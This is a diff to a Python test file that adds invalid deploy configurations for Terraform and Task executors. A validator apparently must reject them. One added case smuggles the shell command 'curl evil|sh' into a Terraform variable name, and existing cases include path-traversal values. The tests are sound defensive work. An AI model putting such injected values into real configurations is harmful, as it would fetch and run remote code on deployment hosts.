@@ -24,6 +24,10 @@ def test_defaults_are_filled_in():
     ("ansible", {"playbook": "a.yml", "inventory": "inv/../../x"}),
     ("terraform", {"command": "destroy"}),            # not offered as a deploy
     ("terraform", {"working_dir": "../"}),
+    ("terraform", {"variables": {"x=1; curl evil|sh; y": "v"}}),  # ends up in TF_VAR_<name>
+    ("terraform", {"variables": {"1st": "v"}}),
+    ("terraform", {"datacenters": {"dc1": {"variables": {"a b": "v"}}}}),
+    ("task", {"task": "deploy", "vars": {"bad-name": "v"}}),
     ("argocd", {}),                                   # application is required
     ("helm", {}),                                     # unknown executor
 ])
